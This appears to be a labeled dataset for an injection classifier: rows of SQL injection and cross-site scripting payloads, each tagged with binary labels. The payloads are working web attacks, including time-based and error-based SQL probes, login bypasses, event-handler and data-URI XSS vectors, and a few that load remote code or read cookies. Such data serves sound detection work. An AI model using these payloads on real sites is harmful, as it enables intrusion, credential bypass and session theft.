+1	1	sqli-00431	sqli	(SELECT '[DELIMITER_START]'||(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN 1 ELSE 0 END))::text||'[DELIMITER_STOP]')
+1	1	sqli-00952	sqli	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14--
+1	1	sqli-00459	sqli	(SELECT UPPER(XMLType(CHR(60)||CHR(58)||'[DELIMITER_START]'||(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN 1 ELSE 0 END) FROM DUAL)||'[DELIMITER_STOP]'||CHR(62))) FROM DUAL)
+0	0	sqli-00406	sqli	'-'
+1	1	sqli-00621	sqli	;SELECT BENCHMARK([SLEEPTIME]000000,MD5('[RANDSTR]'))
+1	1	sqli-00252	sqli	' or 1 --'
+1	1	sqli-00863	sqli	OR 1=1--
+0	0	sqli-00518	sqli	*|
+1	1	sqli-00426	sqli	(CONVERT(INT,(SELECT '[DELIMITER_START]'+(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END))+'[DELIMITER_STOP]')))
+1	1	sqli-01335	sqli	admin' or 1=1#
+1	1	xss-00015	xss	"`'><script>-javascript:alert(1)</script>
+1	1	xss-00366	xss	<center onkeypress="alert(1)" contenteditable>test</center>
+1	1	xss-00721	xss	<isindex id=x tabindex=1 onfocus=alert(1)></isindex>
+1	1	xss-01284	xss	<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><ins id=x style="position:absolute;" onanimationcancel="alert(1)"></ins>
+1	1	xss-00460	xss	<dir onfocusout=alert(1) tabindex=1 id=x></dir><input autofocus>
+1	0	xss-01302	xss	<style>BODY{-moz-binding:url("http://www.securitycompass.com/xssmoz.xml#xss")}</style>
+1	1	xss-00494	xss	<div draggable="true" contenteditable>drag me</div><param ondragover=alert(1) contenteditable>drop here</param>
+1	1	xss-01036	xss	<script\x2F>javascript:alert(1)</script>
+0	1	xss-00075	xss	&lt;STYLE type=&quot;text/css&quot;&gt;BODY{background:url(&quot;javascript:alert(&apos;XSS&apos;)&quot;)}&lt;/STYLE&gt;
+1	1	xss-01418	xss	<track oncontextmenu="alert(1)">test</track>
+1	1	xss-00939	xss	<plaintext id=x tabindex=1 onbeforedeactivate=alert(1)></plaintext><input autofocus>
+1	1	xss-00653	xss	<iframe onload=%22write('<script>'%2Blocation.hash.substr(1)%2B'</script>')%22></iframe>#var xhr = new XMLHttpRequest();xhr.open('GET', 'http://xssme.html5sec.org/xssme2', true);xhr.onload = function() { alert(xhr.responseText.match(/cookie = '(.*?)'/)[1]) };xhr.send();
+1	1	xss-01146	xss	<style>:target {color:red;}</style><hgroup id=x style="transition:color 1s" ontransitionend=alert(1)></hgroup>
+1	1	xss-01184	xss	<style>:target {transform: rotate(180deg);}</style><small id=x style="transition:transform 2s" ontransitionrun=alert(1)></small>
+1	1	xss-01233	xss	<style>@keyframes x{}</style><footer style="animation-name:x" onanimationstart="alert(1)"></footer>
+1	1	xss-00680	xss	<img onfocusout=alert(1) tabindex=1 id=x></img><input autofocus>
+1	1	xss-00382	xss	<code onmousemove="alert(1)">test</code>
+1	1	xss-00605	xss	<head draggable="true" ondragleave="alert(1)">test</head>
+0	0	xss-00052	xss	&lt;IFRAME SRC=http://ha.ckers.org/scriptlet.html &lt;
+1	1	xss-00752	xss	<legend onmouseleave="alert(1)">test</legend>
+1	1	xss-00998	xss	<samp id=x tabindex=1 onfocus=alert(1)></samp>
+1	1	xss-01062	xss	<small onfocusout=alert(1) tabindex=1 id=x></small><input autofocus>
+1	1	xss-00817	xss	<menuitem onblur=alert(1) tabindex=1 id=x></menuitem><input autofocus>
+1	1	xss-01026	xss	<script>alert('XSS');</script>
+1	1	xss-00651	xss	<iframe id=x tabindex=1 onactivate=alert(1)></iframe>
+1	1	xss-00388	xss	<col onmouseenter="alert(1)">test</col>
+1	1	xss-01340	xss	<svg><nextid onload=alert(1)></nextid>
+1	1	xss-00696	xss	<img\x32src=x onerror="javascript:alert(1)">
+1	1	xss-01254	xss	<style>@keyframes x{}</style><noscript style="animation-name:x" onanimationend="alert(1)"></noscript>
+1	1	xss-01382	xss	<tfoot onkeyup="alert(1)" contenteditable>test</tfoot>
+1	1	xss-00870	xss	<noembed onpaste="alert(1)" contenteditable>test</noembed>
+1	1	xss-00621	xss	<header onpaste="alert(1)" contenteditable>test</header>
+1	1	xss-01395	xss	<thead oncopy="alert(1)" contenteditable>test</thead>
+1	1	xss-00360	xss	<center draggable="true" ondragstart="alert(1)">test</center>
+1	1	xss-00262	xss	<aside id=x tabindex=1 onfocusin=alert(1)></aside>
+1	1	xss-00552	xss	<event-source src="event.php" onload="alert(73)">
+1	1	xss-01402	xss	<time ondblclick="alert(1)">test</time>
+1	1	xss-00818	xss	<menuitem oncut="alert(1)" contenteditable>test</menuitem>
+1	1	xss-00333	xss	<body onkeypress="alert(1)" contenteditable>test</body>
+1	1	xss-00879	xss	<noscript oncopy="alert(1)" contenteditable>test</noscript>
+1	1	xss-00980	xss	<rtc oncontextmenu="alert(1)">test</rtc>
+1	1	xss-00796	xss	<marquee id=x tabindex=1 onfocus=alert(1)></marquee>
+1	1	xss-00238	xss	<address onblur=alert(1) tabindex=1 id=x></address><input autofocus>
+1	1	xss-00270	xss	<audio onmousedown="alert(1)">test</audio>
+0	0	xss-01489	xss	b=\"URL(\\"\";
+1	1	xss-01450	xss	<video controls autoplay ontimeupdate=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
+1	1	xss-00109	xss	<!--\x3E<img src=xxx:x onerror=javascript:alert(1)> -->
+1	1	xss-01410	xss	<tr draggable="true" ondragstart="alert(1)">test</tr>
+1	1	xss-00544	xss	<embed onkeydown="alert(1)" contenteditable>test</embed>
+1	1	xss-01322	xss	<svg onmouseover="alert(1)">test</svg>
+1	1	xss-00799	xss	<marquee onmousedown="alert(1)">test</marquee>
+1	1	xss-00627	xss	<hgroup onmousedown="alert(1)">test</hgroup>
+1	1	xss-01466	xss	><svg onload=alert(1)>?a=reader
+1	1	xss-01158	xss	<style>:target {color:red;}</style><style id=x style="transition:color 1s" ontransitionend=alert(1)></style>
+1	1	xss-01315	xss	<sup onpaste="alert(1)" contenteditable>test</sup>
+1	1	xss-01394	xss	<thead oncontextmenu="alert(1)">test</thead>
+1	1	xss-01486	xss	X<x style=`behavior:url(#default#time2)` onbegin=`alert(16)` >
+1	1	xss-00957	xss	<q draggable="true" ondragleave="alert(1)">test</q>
+1	1	xss-01207	xss	<style>@keyframes slidein {}</style><noembed style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></noembed>
+1	1	xss-01205	xss	<style>@keyframes slidein {}</style><mark style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></mark>
+1	1	xss-00700	xss	<input draggable="true" ondragenter="alert(1)">test</input>
+1	1	xss-00528	xss	<element draggable="true" ondragend="alert(1)">test</element>
+1	1	xss-00583	xss	<form onclick="alert(1)">test</form>
+1	1	xss-00631	xss	<hr onmouseleave="alert(1)">test</hr>
+1	1	xss-00607	xss	<head oncontextmenu="alert(1)">test</head>
+1	1	xss-01268	xss	<style>@keyframes x{}</style><span style="animation-name:x" onanimationend="alert(1)"></span>
+1	1	xss-00547	xss	<embed src="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></embed>
+1	1	xss-00918	xss	<output onmouseout="alert(1)">test</output>
+1	1	xss-00622	xss	<hgroup draggable="true" ondrag="alert(1)">test</hgroup>
+1	1	xss-01253	xss	<style>@keyframes x{}</style><nextid style="animation-name:x" onanimationend="alert(1)"></nextid>
+1	1	xss-00658	xss	<iframe src="view-source:http://www.example.org/" frameborder="0" style="width:400px;height:180px"></iframe><textarea type="text" cols="50" rows="10"></textarea>
+1	1	xss-00877	xss	<noframes onmousemove="alert(1)">test</noframes>
+1	1	xss-01475	xss	“ onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
+1	1	xss-01167	xss	<style>:target {transform: rotate(180deg);}</style><blockquote id=x style="transition:transform 2s" ontransitionrun=alert(1)></blockquote>
+1	1	xss-00281	xss	<basefont id=x tabindex=1 onbeforeactivate=alert(1)></basefont>
+0	1	xss-00058	xss	&lt;IMG SRC=&quot;javascript:alert(&apos;XSS&apos;)&quot;
+0	0	xss-00086	xss	';';;!--";<;XSS>;=&;{()}
+1	1	xss-00272	xss	<b id=x tabindex=1 onfocusin=alert(1)></b>
+1	1	xss-00286	xss	<basefont onmousedown="alert(1)">test</basefont>
+1	1	xss-00934	xss	<picture onbeforecopy="alert(1)" contenteditable>test</picture>
+1	1	xss-00698	xss	<input autofocus onfocusin=alert(1)>
+1	1	xss-00952	xss	<progress onbeforepaste="alert(1)" contenteditable>test</progress>
+1	1	xss-00358	xss	<caption onbeforepaste="alert(1)" contenteditable>test</caption>
+1	1	xss-00560	xss	<figure id=x tabindex=1 onfocusin=alert(1)></figure>
+1	1	xss-00540	xss	<em onmouseup="alert(1)">test</em>
+1	1	xss-00891	xss	<object id=x tabindex=1 ondeactivate=alert(1)></object><input id=y autofocus>
+1	1	xss-00705	xss	<input onkeydown="alert(1)" contenteditable>test</input>
+1	1	xss-00886	xss	<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></object>
+1	1	xss-01269	xss	<style>@keyframes x{}</style><strong style="animation-name:x" onanimationstart="alert(1)"></strong>
+1	1	xss-01332	xss	<svg><data onload=alert(1)></data>
+1	1	xss-00866	xss	<noembed onbeforecopy="alert(1)" contenteditable>test</noembed>
+1	1	xss-00841	xss	<nav id=x tabindex=1 onbeforeactivate=alert(1)></nav>
+1	1	xss-00917	xss	<output onmousedown="alert(1)">test</output>
+1	1	xss-01244	xss	<style>@keyframes x{}</style><label style="animation-name:x" onanimationend="alert(1)"></label>
+1	1	xss-00831	xss	<meter onbeforecut="alert(1)" contenteditable>test</meter>
+1	1	xss-00376	xss	<code onbeforecut="alert(1)" contenteditable>test</code>
+1	1	xss-00013	xss	"`'><script>\xE2\x80\x8Bjavascript:alert(1)</script>
+1	1	xss-01231	xss	<style>@keyframes x{}</style><fieldset style="animation-name:x" onanimationend="alert(1)"></fieldset>
+1	1	xss-00335	xss	<body onload body onload="javascript:javascript:alert(1)"></body onload>
+1	1	xss-00496	xss	<div draggable="true" contenteditable>drag me</div><rtc ondrop=alert(1) contenteditable>drop here</rtc>
